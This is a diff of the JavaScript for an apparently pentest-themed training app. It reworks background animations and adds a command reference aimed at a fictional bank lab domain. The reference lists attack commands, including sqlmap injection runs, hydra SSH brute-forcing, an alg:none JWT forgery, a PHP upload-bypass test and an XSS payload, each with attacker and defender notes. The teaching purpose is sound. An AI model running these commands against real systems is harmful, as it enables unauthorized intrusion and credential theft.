+    bctx.arc(p.x, p.y, p.size * p.life * 3, 0, Math.PI * 2);
     bctx.globalAlpha = p.life;
-    bctx.fillStyle = p.color;
+    bctx.fillStyle = grad;
     bctx.fill();
     p.x += p.vx;
     p.y += p.vy;
-    p.vy += 0.14;
+    p.vy += 0.12;
     p.life -= p.decay;
   }
   bctx.globalAlpha = 1;
@@ -1264,54 +1290,91 @@ function animateBurst() {
 animateBurst();
 
 // ═══════════════════════════════════════════════
-// LEFT & RIGHT BACKGROUND CANVASES
+// BACKGROUND MAGIC: cyber grid shimmer + drifting energy sparks (no bubbles)
 // ═══════════════════════════════════════════════
 const bgCanvas = document.getElementById('bg-canvas');
 const bgCtx = bgCanvas.getContext('2d');
-let bubbles = [];
+let sparks = [];
+let shimmers = [];
+
 function resizeBg() { bgCanvas.width = window.innerWidth; bgCanvas.height = window.innerHeight; }
 resizeBg();
 window.addEventListener('resize', resizeBg);
 
+function leftBounds() {
+  const kp = document.getElementById('kali-panel');
+  if (!kp) return { w: bgCanvas.width, h: bgCanvas.height };
+  const r = kp.getBoundingClientRect();
+  return { w: r.width, h: r.height };
+}
+
 setInterval(() => {
-  const maxX = bgCanvas.width * 0.7;
-  bubbles.push({
-    x: Math.random() * maxX,
-    y: bgCanvas.height + 20,
-    r: 2 + Math.random() * 8,
-    speed: 0.5 + Math.random() * 1.2,
-    drift: (Math.random() - 0.5) * 0.5,
-    alpha: 0.04 + Math.random() * 0.08
+  const { w } = leftBounds();
+  sparks.push({
+    x: Math.random() * w,
+    y: bgCanvas.height + 10,
+    r: 1 + Math.random() * 2.2,
+    speed: 0.3 + Math.random() * 0.9,
+    drift: (Math.random() - 0.5) * 0.4,
+    twinkle: Math.random() * Math.PI * 2,
+    hue: 185 + Math.random() * 45
   });
-}, 140);
+}, 170);
 
 let scanY = 0;
 function drawBg() {
   const ctx = bgCtx;
   ctx.clearRect(0, 0, bgCanvas.width, bgCanvas.height);
-  const W = bgCanvas.width * 0.7;
-  const H = bgCanvas.height;
+  const { w: W, h: H } = leftBounds();
+
   ctx.strokeStyle = '#00d4ff';
   ctx.lineWidth = 0.5;
   ctx.globalAlpha = 0.03;
   for (let x = 0; x < W; x += 50) { ctx.beginPath(); ctx.moveTo(x, 0); ctx.lineTo(x, H); ctx.stroke(); }
   for (let y = 0; y < H; y += 50) { ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(W, y); ctx.stroke(); }
+
   ctx.globalAlpha = 0.05;
   ctx.fillStyle = '#00d4ff';
   ctx.fillRect(0, scanY, W, 2);
   scanY = (scanY + 1.1) % H;
-  ctx.globalAlpha = 1;
-  for (let i = bubbles.length - 1; i >= 0; i--) {
-    const b = bubbles[i];
-    ctx.beginPath();
-    ctx.arc(b.x, b.y, b.r, 0, Math.PI * 2);
-    ctx.strokeStyle = '#00d4ff';
-    ctx.globalAlpha = b.alpha;
-    ctx.stroke();
-    b.y -= b.speed;
-    b.x += b.drift;
-    if (b.y < -40) bubbles.splice(i, 1);
+
+  // occasional rune/grid shimmer flash at a grid intersection
+  if (Math.random() < 0.035) {
+    shimmers.push({
+      x: Math.floor(Math.random() * (W / 50)) * 50,
+      y: Math.floor(Math.random() * (H / 50)) * 50,
+      life: 1
+    });
   }
+  for (let i = shimmers.length - 1; i >= 0; i--) {
+    const s = shimmers[i];
+    ctx.globalAlpha = s.life * 0.5;
+    ctx.fillStyle = '#39e8ff';
+    ctx.beginPath();
+    ctx.arc(s.x, s.y, 5 + (1 - s.life) * 10, 0, Math.PI * 2);
+    ctx.fill();
+    s.life -= 0.03;
+    if (s.life <= 0) shimmers.splice(i, 1);
+  }
+
+  // drifting energy sparks (glowing points, not stroked bubble circles)
+  ctx.globalAlpha = 1;
+  for (let i = sparks.length - 1; i >= 0; i--) {
+    const s = sparks[i];
+    s.twinkle += 0.1;
+    const alpha = 0.22 + 0.22 * Math.sin(s.twinkle);
+    const grad = ctx.createRadialGradient(s.x, s.y, 0, s.x, s.y, s.r * 4);
+    grad.addColorStop(0, `hsla(${s.hue},100%,70%,${alpha})`);
+    grad.addColorStop(1, 'hsla(200,100%,60%,0)');
+    ctx.fillStyle = grad;
+    ctx.beginPath();
+    ctx.arc(s.x, s.y, s.r * 4, 0, Math.PI * 2);
+    ctx.fill();
+    s.y -= s.speed;
+    s.x += s.drift;
+    if (s.y < -20) sparks.splice(i, 1);
+  }
+
   ctx.globalAlpha = 1;
   requestAnimationFrame(drawBg);
 }
@@ -1319,7 +1382,7 @@ drawBg();
 
 const rCanvas = document.getElementById('r-bg-canvas');
 const rCtx = rCanvas.getContext('2d');
-let rBubbles = [];
+let rSparks = [];
 let hueShift = 0;
 function resizeRBg() {
   const rp = document.getElementById('right-panel');
@@ -1330,33 +1393,39 @@ setTimeout(resizeRBg, 80);
 
 setInterval(() => {
   if (!rCanvas.width) return;
-  rBubbles.push({
+  rSparks.push({
     x: Math.random() * rCanvas.width,
-    y: rCanvas.height + 20,
-    r: 5 + Math.random() * 16,
-    speed: 0.35 + Math.random() * 1,
+    y: rCanvas.height + 10,
+    r: 0.8 + Math.random() * 1.6,
+    speed: 0.25 + Math.random() * 0.7,
+    twinkle: Math.random() * Math.PI * 2,
     hueOffset: Math.random() * 60
   });
-}, 220);
+}, 230);
 
 function drawRBg() {
   rCtx.clearRect(0, 0, rCanvas.width, rCanvas.height);
   hueShift = (hueShift + 0.2) % 360;
-  for (let i = rBubbles.length - 1; i >= 0; i--) {
-    const b = rBubbles[i];
+  for (let i = rSparks.length - 1; i >= 0; i--) {
+    const s = rSparks[i];
+    s.twinkle += 0.09;
+    const alpha = 0.18 + 0.18 * Math.sin(s.twinkle);
+    const grad = rCtx.createRadialGradient(s.x, s.y, 0, s.x, s.y, s.r * 5);
+    grad.addColorStop(0, `hsla(${hueShift + s.hueOffset}, 100%, 65%, ${alpha})`);
+    grad.addColorStop(1, 'hsla(200,100%,60%,0)');
+    rCtx.fillStyle = grad;
     rCtx.beginPath();
-    rCtx.arc(b.x, b.y, b.r, 0, Math.PI * 2);
-    rCtx.fillStyle = `hsla(${hueShift + b.hueOffset}, 100%, 55%, 0.06)`;
+    rCtx.arc(s.x, s.y, s.r * 5, 0, Math.PI * 2);
     rCtx.fill();
-    b.y -= b.speed;
-    if (b.y < -40) rBubbles.splice(i, 1);
+    s.y -= s.speed;
+    if (s.y < -20) rSparks.splice(i, 1);
   }
   requestAnimationFrame(drawRBg);
 }
 drawRBg();
 
 // ═══════════════════════════════════════════════
-// MOTIVATION & TIPS
+// MOTIVATION QUOTES (secondary "Field Notes" segment)
 // ═══════════════════════════════════════════════
 const MOTIVATION_QUOTES = [
   '// "Speed is the product of skill. Skill is the product of practice."',
@@ -1364,45 +1433,11 @@ const MOTIVATION_QUOTES = [
   '// "The shell rewards precision before speed. Accuracy first."',
   '// "It always seems impossible until it is done. — Nelson Mandela"',
   '// "Every master in the terminal once mistyped a flag."',
-  '// "Discipline: Choose what you want most over what feels easy right now."'
+  '// "Discipline: Choose what you want most over what feels easy right now."',
+  '// "A penetration tester who cannot type cleanly cannot work quietly."',
+  '// "Enumeration is 80% of the job. Exploitation is the easy 20%."',
+  '// "Log everything. Assume the defender is watching."'
 ];
-
-const COMMAND_HINTS = [
-  { type: 'command', cmd: 'nmap -sV -sC -p- 10.10.10.15', meaning: 'Probe all 65,535 TCP ports with default scripts and service version detection' },
-  { type: 'command', cmd: 'hydra -l admin -P rockyou.txt ssh://10.10.10.15', meaning: 'Test SSH credentials against a target host using a wordlist' },
-  { type: 'command', cmd: 'find / -perm -4000 2>/dev/null', meaning: 'Search for SUID binaries while hiding permission-denied errors' },
-  { type: 'tip', cmd: 'Always verify flags and targets before pressing ENTER', meaning: 'In real engagements, accuracy prevents noisy scans and typos' }
-];
-
-let tickerIndex = 0;
-let tickerActiveSlot = 'a';
-function buildTickerCard(item) {
-  const cls = item.type === 'command' ? 'command' : 'tip';
-  const lbl = item.type === 'command' ? 'COMMAND INTEL' : 'OPERATOR TIP';
-  return `
-    <div class="ticker-type ${cls}"><div class="ticker-dot"></div>${lbl}</div>
-    <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
-    <div class="ticker-meaning">${escapeHtml(item.meaning)}</div>
-  `;
-}
-function initTicker() {
-  const a = document.getElementById('ticker-card-a');
-  a.innerHTML = buildTickerCard(COMMAND_HINTS[0]);
-  a.classList.add('visible');
-  setInterval(() => {
-    const outSlot = tickerActiveSlot;
-    const inSlot = outSlot === 'a' ? 'b' : 'a';
-    const outCard = document.getElementById('ticker-card-' + outSlot);
-    const inCard = document.getElementById('ticker-card-' + inSlot);
-    tickerIndex = (tickerIndex + 1) % COMMAND_HINTS.length;
-    inCard.innerHTML = buildTickerCard(COMMAND_HINTS[tickerIndex]);
-    inCard.classList.remove('visible', 'exit');
-    outCard.classList.add('exit');
-    outCard.classList.remove('visible');
-    requestAnimationFrame(() => inCard.classList.add('visible'));
-    tickerActiveSlot = inSlot;
-  }, 9000);
-}
 
 let motIndex = 0;
 function initMotivationSpace() {
@@ -1420,35 +1455,133 @@ function initMotivationSpace() {
 }
 
 // ═══════════════════════════════════════════════
-// COMMAND DATABASE (NMAP, HYDRA, SEARCH, LINUX, WIN, NET, PENTEST, FORENSICS)
+// ADVANCED COMMAND DATABASE
+// cat: recon | scan | web | auth | exploit | privesc | windows | ad | soc | forensics | cloud
+// diff: advanced | expert
+// env: the lab/system this command targets
 // ═══════════════════════════════════════════════
 const COMMANDS = [
-  { cat: 'network', cmd: 'nmap -sV -sC 10.10.10.15', meaning: 'Nmap: Runs default NSE scripts (-sC) and detects service/version info (-sV) on 10.10.10.15.' },
-  { cat: 'network', cmd: 'nmap -p- --min-rate 5000 10.10.10.15', meaning: 'Nmap: Scans all 65,535 TCP ports (-p-) at a minimum rate of 5,000 packets/sec.' },
-  { cat: 'network', cmd: 'nmap -sS -O -oA scan_out 192.168.1.10', meaning: 'Nmap: Performs a stealth SYN scan (-sS) with OS detection (-O) and saves all output formats (-oA).' },
-  { cat: 'network', cmd: 'nmap --script vuln 10.10.10.20', meaning: 'Nmap: Runs vulnerability detection scripts against open services on the target.' },
-  { cat: 'pentest', cmd: 'hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.15', meaning: 'Hydra: Brute-forces SSH login using username "admin" (-l) and password list rockyou.txt (-P).' },
-  { cat: 'pentest', cmd: 'hydra -L users.txt -P pass.txt ftp://10.10.10.15 -t 4', meaning: 'Hydra: Tests multiple usernames (-L) and passwords (-P) against FTP using 4 parallel tasks (-t 4).' },
-  { cat: 'pentest', cmd: 'hydra -l root -p toor smb://192.168.1.50', meaning: 'Hydra: Tests a single username and password pair against an SMB service.' },
-  { cat: 'linux', cmd: 'grep -rnw "/var/log/" -e "Failed password"', meaning: 'Search (grep): Recursively (-r) searches line numbers (-n) for whole words (-w) matching "Failed password" in /var/log/.' },
-  { cat: 'linux', cmd: 'find / -perm -4000 -type f 2>/dev/null', meaning: 'Search (find): Locates SUID executable files across the filesystem while hiding permission errors (2>/dev/null).' },
-  { cat: 'linux', cmd: 'find /var/www -name "*.env" 2>/dev/null', meaning: 'Search (find): Finds .env configuration files inside /var/www that may hold secrets.' },
-  { cat: 'linux', cmd: 'grep -iE "password|secret|api_key" /etc/nginx/* 2>/dev/null', meaning: 'Search (grep): Case-insensitive (-i) regex (-E) search for credentials inside Nginx configs.' },
-  { cat: 'linux', cmd: 'sudo -l', meaning: 'Linux: Lists commands the current user is allowed to run with sudo privileges.' },
-  { cat: 'linux', cmd: 'ps aux | grep root', meaning: 'Linux + Search: Lists running processes (ps aux) and filters lines owned by root.' },
-  { cat: 'linux', cmd: 'ss -tulpn', meaning: 'Linux: Shows listening TCP/UDP sockets and their owning processes.' },
-  { cat: 'linux', cmd: 'python3 -c "import pty; pty.spawn(\'/bin/bash\')"', meaning: 'Linux: Spawns an interactive /bin/bash PTY shell from a restricted shell.' },
-  { cat: 'windows', cmd: 'whoami /priv', meaning: 'Windows: Displays privilege tokens enabled for the current user session.' },
-  { cat: 'windows', cmd: 'ipconfig /all', meaning: 'Windows: Shows full IP, DNS, DHCP, and MAC configuration for all network adapters.' },
-  { cat: 'windows', cmd: 'net localgroup administrators', meaning: 'Windows: Lists member accounts in the local Administrators group.' },
-  { cat: 'windows', cmd: 'powershell -ep bypass', meaning: 'Windows: Starts PowerShell with execution policy bypassed for local script testing.' },
-  { cat: 'pentest', cmd: 'gobuster dir -u http://10.10.10.15 -w /usr/share/wordlists/dirb/common.txt', meaning: 'Pentest: Enumerates hidden directories and files on a web server using a wordlist.' },
-  { cat: 'pentest', cmd: 'sqlmap -u "http://10.10.10.15/item?id=1" --dbs', meaning: 'Pentest: Tests a URL parameter for SQL injection and enumerates database names (--dbs).' },
-  { cat: 'pentest', cmd: 'searchsploit apache 2.4.49', meaning: 'Pentest: Searches the Exploit-DB archive offline for exploits matching Apache 2.4.49.' },
-  { cat: 'forensics', cmd: 'strings -n 8 suspicious.bin | grep -i http', meaning: 'Forensics + Search: Extracts ASCII strings of length 8+ and filters for URLs.' },
-  { cat: 'forensics', cmd: 'exiftool evidence.jpg', meaning: 'Forensics: Reads embedded metadata, timestamps, and device info from an image file.' },
-  { cat: 'forensics', cmd: 'volatility -f memory.dmp pslist', meaning: 'Forensics: Lists active processes from a memory dump image in Volatility.' }
+/* ---------------- RECON / OSINT ---------------- */
+{cat:'recon',diff:'advanced',env:'External recon — NileTrust Bank lab domain',cmd:'whois niletrust-bank.lab',what:'Pulls WHOIS registration data for the domain: registrar, name servers, creation/expiry dates.',flags:'<b>whois</b> queries the registry database directly — no flags here, just the target domain.',attacker:'Builds a picture of the organisation behind a domain before active scanning begins.',defender:'Monitor for WHOIS lookups from unusual IP ranges preceding a wave of scanning — often the first recon signal.'},
+{cat:'recon',diff:'advanced',env:'DNS recon — authorized lab zone',cmd:'dig axfr @ns1.niletrust-bank.lab niletrust-bank.lab',what:'Attempts a DNS zone transfer (AXFR) from the name server, which would dump every record in the zone if misconfigured.',flags:'<b>axfr</b> requests a full zone transfer. <b>@ns1...</b> targets that specific name server. A properly hardened server refuses this.',attacker:'A successful AXFR instantly reveals every subdomain, internal host and mail server — a critical misconfiguration.',defender:'Restrict zone transfers to known secondary DNS servers only; alert on AXFR attempts from unexpected source IPs.'},
+{cat:'recon',diff:'advanced',env:'Subdomain enumeration — lab target',cmd:'subfinder -d niletrust-bank.lab -silent -o subs.txt',what:'Passively enumerates subdomains using certificate transparency logs and public sources.',flags:'<b>-d</b> sets the domain. <b>-silent</b> suppresses banner noise. <b>-o</b> writes results to a file for chaining into later tools.',attacker:'Expands the attack surface — staging, VPN, and admin portals are often found via subdomains.',defender:'Certificate transparency log monitoring can alert you the moment a new subdomain cert is issued.'},
+{cat:'recon',diff:'advanced',env:'Subdomain recon — lab target',cmd:'amass enum -passive -d niletrust-bank.lab',what:'Runs OWASP Amass in passive mode, aggregating subdomains from dozens of OSINT sources without touching the target directly.',flags:'<b>enum</b> is the enumeration subcommand. <b>-passive</b> avoids active DNS resolution, staying stealthy. <b>-d</b> sets the domain.',attacker:'Passive mode leaves no trace on the target\'s own infrastructure since no requests hit it directly.',defender:'Passive OSINT recon is largely invisible to the target — defenders instead rely on threat intel feeds and brand-monitoring services.'},
+{cat:'recon',diff:'advanced',env:'Email/people OSINT — lab target',cmd:'theHarvester -d niletrust-bank.lab -b all -l 200',what:'Harvests emails, employee names, and hosts tied to a domain from search engines and public sources.',flags:'<b>-d</b> sets the domain. <b>-b all</b> queries every supported source/backend. <b>-l 200</b> caps results per source at 200.',attacker:'Harvested emails feed directly into password-spray or phishing-simulation target lists (with authorization).',defender:'Reduce employee email exposure on public sites; enforce MFA so a leaked address alone cannot be abused.'},
+{cat:'recon',diff:'expert',env:'OSINT pivoting — lab target',cmd:'recon-ng -w niletrust_wsp -m recon/domains-hosts/hackertarget',what:'Launches Recon-ng\'s workspace-based framework and runs the HackerTarget module to resolve hosts for the domain.',flags:'<b>-w</b> selects/creates a workspace to store findings. <b>-m</b> loads a specific module by its module path.',attacker:'Recon-ng chains dozens of modules so findings (hosts, creds, profiles) build on each other automatically.',defender:'Nothing to block directly — the defense is minimizing what\'s publicly indexable in the first place.'},
+{cat:'recon',diff:'advanced',env:'WAF fingerprinting — lab web app',cmd:'wafw00f https://portal.niletrust-bank.lab',what:'Sends crafted requests to detect whether a Web Application Firewall is present and identifies which product.',flags:'No flags needed — just the target URL. wafw00f analyses response headers, cookies and behavior differences.',attacker:'Knowing the WAF vendor lets a tester choose payload encodings known to bypass that specific product.',defender:'A detectable WAF signature is itself a finding — some orgs intentionally mask WAF headers to slow down fingerprinting.'},
+{cat:'recon',diff:'advanced',env:'Tech stack fingerprinting — lab web app',cmd:'whatweb -a 3 https://portal.niletrust-bank.lab',what:'Identifies the web technology stack: CMS, JS libraries, server software, and version banners.',flags:'<b>-a 3</b> sets aggression level 3 (max), sending more probes for deeper fingerprinting than the default passive level.',attacker:'Version banners point straight to known CVEs for that exact software version.',defender:'Strip or generalize version banners in HTTP headers (Server, X-Powered-By) to deny easy fingerprinting.'},
+
+/* ---------------- SCANNING / NETWORK ---------------- */
+{cat:'scan',diff:'advanced',env:'Host discovery — lab subnet 192.168.56.0/24',cmd:'nmap -sn 192.168.56.0/24',what:'Performs a ping sweep across the whole subnet to discover which hosts are alive, without port scanning them.',flags:'<b>-sn</b> disables port scan and runs host discovery only (ARP on local segments, ICMP/TCP elsewhere).',attacker:'Fast first step to map out which of 254 possible hosts are actually worth targeting.',defender:'ARP sweep traffic across a subnet in seconds is a strong indicator of internal recon — watch for it in NetFlow.'},
+{cat:'scan',diff:'advanced',env:'Service/version scan — lab host 192.168.56.101',cmd:'nmap -sV -sC -p- -oN full_scan.txt 192.168.56.101',what:'Full TCP port range scan with service/version detection and default NSE scripts, saved to a file.',flags:'<b>-sV</b> probes open ports to fingerprint service/version. <b>-sC</b> runs the default-safe NSE script set. <b>-p-</b> scans all 65,535 TCP ports. <b>-oN</b> writes normal-format output to disk.',attacker:'This single command usually produces 80% of what\'s needed to plan the next phase of an engagement.',defender:'A full 65k-port scan is loud and slow — IDS/IPS should flag the sheer volume of SYN packets from one source.'},
+{cat:'scan',diff:'expert',env:'Stealth scan — lab host, IDS-evasion exercise',cmd:'nmap -sS -T2 -f --data-length 24 -Pn 192.168.56.101',what:'A slow, fragmented SYN scan designed to reduce the chance of IDS detection while skipping host discovery.',flags:'<b>-sS</b> half-open SYN scan (never completes the handshake). <b>-T2</b> "polite" timing template, much slower. <b>-f</b> fragments packets to dodge simple packet-inspection rules. <b>--data-length 24</b> pads packets to break signature matching on size. <b>-Pn</b> skips host discovery and assumes the host is up.',attacker:'Used specifically to test whether a client\'s detection stack catches a deliberately evasive scan.',defender:'Modern IDS reassembles fragments before inspection — if yours doesn\'t, that\'s a finding worth reporting.'},
+{cat:'scan',diff:'advanced',env:'OS fingerprinting — lab host',cmd:'nmap -O --osscan-guess 192.168.56.101',what:'Attempts to identify the target\'s operating system by analysing quirks in its TCP/IP stack responses.',flags:'<b>-O</b> enables OS detection. <b>--osscan-guess</b> makes Nmap guess more aggressively when the match isn\'t perfect.',attacker:'Knowing the exact OS/kernel narrows down which exploits and privesc techniques are even possible.',defender:'OS fingerprinting relies on subtle stack behavior — not easily blocked, but host fingerprint randomization exists on some OSes.'},
+{cat:'scan',diff:'advanced',env:'Fast internal sweep — large lab range',cmd:'masscan -p1-65535 192.168.56.0/24 --rate 10000',what:'An extremely fast asynchronous port scanner that can sweep huge ranges in seconds, trading accuracy for speed.',flags:'<b>-p1-65535</b> scans every TCP port. <b>--rate 10000</b> sends 10,000 packets/sec — much faster than Nmap\'s default.',attacker:'Used to triage large networks quickly, then hand promising hosts off to Nmap for deep, accurate scanning.',defender:'A 10k pps scan generates a massive, obvious spike in connection attempts — trivially detected by any flow monitor.'},
+{cat:'scan',diff:'advanced',env:'UDP service discovery — lab host',cmd:'nmap -sU --top-ports 50 192.168.56.101',what:'Scans the 50 most common UDP ports, since UDP scanning is slow and often skipped by beginners.',flags:'<b>-sU</b> switches to UDP scan mode. <b>--top-ports 50</b> limits the scan to the 50 statistically most common UDP ports for speed.',attacker:'UDP services (DNS, SNMP, NTP) are frequently misconfigured and overlooked — a rich target for an advanced tester.',defender:'Rate-limit or alert on ICMP port-unreachable floods, which UDP scanning against closed ports generates.'},
+{cat:'scan',diff:'advanced',env:'NSE vulnerability scripts — lab host',cmd:'nmap --script vuln -p 445,80,443 192.168.56.101',what:'Runs Nmap\'s vulnerability-detection script category against specific ports to check for known flaws.',flags:'<b>--script vuln</b> loads every NSE script tagged "vuln". <b>-p</b> restricts the scan to SMB and web ports for speed.',attacker:'A quick way to flag low-hanging, pre-known CVEs (e.g. EternalBlue on 445) before manual verification.',defender:'NSE vuln scripts send very recognisable probe patterns — most IDS rulesets have signatures for them.'},
+{cat:'scan',diff:'advanced',env:'Packet crafting — lab host behind firewall',cmd:'hping3 -S -p 80 -c 3 192.168.56.101',what:'Crafts and sends custom TCP SYN packets to a specific port, useful when standard tools are blocked or filtered.',flags:'<b>-S</b> sets the SYN flag. <b>-p 80</b> targets port 80. <b>-c 3</b> sends exactly 3 packets.',attacker:'Lets a tester probe firewall rules precisely, one crafted packet at a time, when automated scanners get blocked.',defender:'Firewalls should log and rate-limit SYN packets from a single source that don\'t complete a handshake.'},
+{cat:'scan',diff:'advanced',env:'Live traffic capture — lab segment',cmd:'tcpdump -i eth0 -w capture.pcap port 445',what:'Captures all traffic on port 445 (SMB) from the eth0 interface and writes it to a pcap file for later analysis in Wireshark.',flags:'<b>-i eth0</b> selects the interface. <b>-w capture.pcap</b> writes raw packets to a file instead of printing them.',attacker:'Captures NTLM handshakes or clear-text protocol data that can later be analysed or cracked offline.',defender:'Span/mirror port captures are a core blue-team technique for building a baseline of "normal" network behavior.'},
+
+/* ---------------- WEB / BANK-STYLE PENTEST ---------------- */
+{cat:'web',diff:'advanced',env:'NileTrust Bank portal — lab web app',cmd:'gobuster dir -u https://portal.niletrust-bank.lab -w /usr/share/wordlists/dirb/common.txt -x php,bak,old -t 40',what:'Brute-forces hidden directories and files on the bank portal, including common backup and PHP extensions.',flags:'<b>dir</b> selects directory-bruteforce mode. <b>-u</b> target URL. <b>-w</b> wordlist path. <b>-x php,bak,old</b> also tries those extensions on every word. <b>-t 40</b> runs 40 concurrent threads.',attacker:'Backup files like config.php.bak or admin.old frequently leak credentials or source code.',defender:'Never leave backup/editor temp files on a production web root; a WAF rule blocking known backup extensions is cheap insurance.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank portal — lab web app',cmd:'ffuf -u https://portal.niletrust-bank.lab/api/FUZZ -w api_endpoints.txt -mc 200,201,301,302',what:'Fuzzes the /api/ path to discover hidden REST endpoints, only keeping responses with interesting status codes.',flags:'<b>FUZZ</b> is the injection point in the URL. <b>-w</b> is the wordlist of candidate endpoint names. <b>-mc</b> matches only these HTTP status codes, filtering noise.',attacker:'Undocumented internal API endpoints (e.g. /api/admin, /api/debug) are a classic source of bank-app vulnerabilities.',defender:'All API endpoints — even "internal" ones — need authentication enforced server-side, not hidden through obscurity.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — account transfer endpoint, lab',cmd:'sqlmap -u "https://portal.niletrust-bank.lab/transfer?acct=1001" --cookie="session=abc123" --batch --dbs',what:'Tests the acct parameter for SQL injection using an authenticated session cookie, then lists accessible databases if vulnerable.',flags:'<b>-u</b> target URL with the parameter to test. <b>--cookie</b> supplies a session cookie for authenticated testing. <b>--batch</b> accepts sqlmap\'s default answers non-interactively. <b>--dbs</b> enumerates database names.',attacker:'A SQLi finding in a financial transfer endpoint is critical-severity — could expose every customer account.',defender:'Use parameterized queries/prepared statements everywhere; never trust session or parameter values even from logged-in users.'},
+{cat:'web',diff:'expert',env:'NileTrust Bank — login form, lab app',cmd:'sqlmap -u "https://portal.niletrust-bank.lab/login" --data="user=admin&pass=test" --technique=B --level=5 --risk=3',what:'Tests a POST login form for blind boolean-based SQL injection with sqlmap\'s most thorough detection settings.',flags:'<b>--data</b> supplies the POST body to test. <b>--technique=B</b> restricts testing to boolean-based blind injection only. <b>--level=5</b> and <b>--risk=3</b> are sqlmap\'s maximum thoroughness/aggressiveness settings — can cause data changes, lab-only.',attacker:'Blind SQLi on a login form can let an attacker bypass authentication entirely without ever seeing direct output.',defender:'Rate-limit login attempts and use WAF rules tuned for boolean-based injection patterns (AND 1=1 style payloads).'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — CMS plugin check, lab',cmd:'wpscan --url https://blog.niletrust-bank.lab --enumerate vp,vt,u --api-token <TOKEN>',what:'Scans a WordPress install for vulnerable plugins, vulnerable themes, and valid usernames.',flags:'<b>--enumerate vp,vt,u</b> specifically targets vulnerable-plugins, vulnerable-themes, and users. <b>--api-token</b> authenticates against the WPScan vulnerability database for CVE matching.',attacker:'Outdated plugins are the #1 WordPress compromise vector — this finds them in seconds.',defender:'Automate plugin/theme patching and disable user enumeration via the REST API and author archive pages.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — general web audit, lab',cmd:'nikto -h https://portal.niletrust-bank.lab -Tuning 123b',what:'Runs a broad web server vulnerability scan tuned to specific check categories: interesting files, misconfig, and injection.',flags:'<b>-h</b> sets the host/URL. <b>-Tuning 123b</b> restricts checks to categories 1 (file retrieval), 2 (misconfiguration), 3 (information disclosure) and b (SQLi) to cut scan time.',attacker:'Quickly surfaces default files, outdated server banners, and obvious misconfigurations before deeper manual testing.',defender:'Nikto\'s signatures match well-known default paths — removing default/sample content kills most of these findings for free.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — API headers check, lab',cmd:'curl -s -I -X OPTIONS https://portal.niletrust-bank.lab/api/accounts',what:'Sends an OPTIONS request to see which HTTP methods the API endpoint allows, revealing possibly dangerous verbs.',flags:'<b>-s</b> silent mode (no progress meter). <b>-I</b> fetch headers only. <b>-X OPTIONS</b> sets the HTTP method explicitly.',attacker:'Finding PUT or DELETE allowed on an endpoint that should be GET-only often means missing authorization checks.',defender:'Explicitly disable unused HTTP verbs at the web server/framework level, don\'t rely on "nobody will try them".'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — JWT token, lab app',cmd:'curl -s https://portal.niletrust-bank.lab/api/me -H "Authorization: Bearer eyJhbGciOiJub25lIn0..."',what:'Sends a forged JWT with the algorithm set to "none" to test whether the API improperly trusts unsigned tokens.',flags:'<b>-H "Authorization: Bearer ..."</b> supplies the crafted token. The "alg: none" header is the actual attack payload being tested.',attacker:'The classic "alg:none" JWT bypass — if the backend doesn\'t enforce signature algorithm, auth can be fully bypassed.',defender:'Always explicitly whitelist accepted JWT algorithms server-side and reject "none" outright.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — file upload feature, lab',cmd:'curl -F "file=@shell.php.jpg;type=image/jpeg" https://portal.niletrust-bank.lab/upload',what:'Uploads a file with a double extension and a spoofed MIME type to test upload filter bypass.',flags:'<b>-F</b> sends multipart/form-data. <b>@shell.php.jpg</b> is the local file. <b>;type=image/jpeg</b> overrides the declared Content-Type to look benign.',attacker:'Tests whether upload validation checks only the MIME type/extension and not the actual file content.',defender:'Validate file content (magic bytes), re-encode images server-side, and never execute code from the upload directory.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — directory brute force, lab',cmd:'feroxbuster -u https://portal.niletrust-bank.lab -w raft-large-words.txt -x json,bak -C 404,403',what:'Recursive content discovery that automatically follows into discovered directories, filtering out known noise codes.',flags:'<b>-w</b> wordlist. <b>-x json,bak</b> extension list to try. <b>-C 404,403</b> excludes those status codes from results to cut noise.',attacker:'Recursive discovery finds nested admin panels (/api/v1/admin/reports) that flat scanners like gobuster might miss.',defender:'Apply consistent auth middleware at the route level, not per-page, so nested paths can\'t slip through unauthenticated.'},
+{cat:'web',diff:'expert',env:'NileTrust Bank — nuclei template scan, lab',cmd:'nuclei -u https://portal.niletrust-bank.lab -t cves/ -severity critical,high',what:'Runs the nuclei scanner\'s community CVE template set against the target, filtered to only high/critical findings.',flags:'<b>-u</b> target. <b>-t cves/</b> loads the CVE template category. <b>-severity</b> filters output by severity rating.',attacker:'Nuclei templates are community-maintained and updated constantly — a fast way to check for the latest disclosed CVEs.',defender:'Patch cadence matters more than any single control here — nuclei templates usually land within days of public disclosure.'},
+{cat:'web',diff:'advanced',env:'NileTrust Bank — XSS probe, lab app',cmd:'curl -s "https://portal.niletrust-bank.lab/search?q=<svg onload=alert(1)>" -o /tmp/resp.html',what:'Sends a classic reflected-XSS test payload in a search parameter and saves the raw response for inspection.',flags:'<b>-s</b> silent. The query string itself is the test payload. <b>-o</b> saves the response body to a file instead of printing it.',attacker:'If the payload reflects unescaped in the saved HTML, the search page is vulnerable to reflected XSS.',defender:'Context-aware output encoding (HTML entity encoding) on every reflected parameter closes this class of bug entirely.'},
+
+/* ---------------- AUTH / CREDENTIALS ---------------- */
+{cat:'auth',diff:'advanced',env:'NileTrust Bank — SSH service, isolated lab account',cmd:'hydra -l svc_backup -P rockyou.txt -t 4 -f ssh://192.168.56.101',what:'Brute-forces the password for a single known service account over SSH, stopping as soon as one works.',flags:'<b>-l</b> fixes the username. <b>-P</b> supplies a password wordlist. <b>-t 4</b> limits to 4 parallel connections to avoid lockout/alerting. <b>-f</b> stops on first valid credential found.',attacker:'Service accounts are frequently exempt from password-rotation policy, making them prime brute-force targets.',defender:'Enforce account lockout and anomaly alerting even on "non-interactive" service accounts, and rotate their credentials.'},
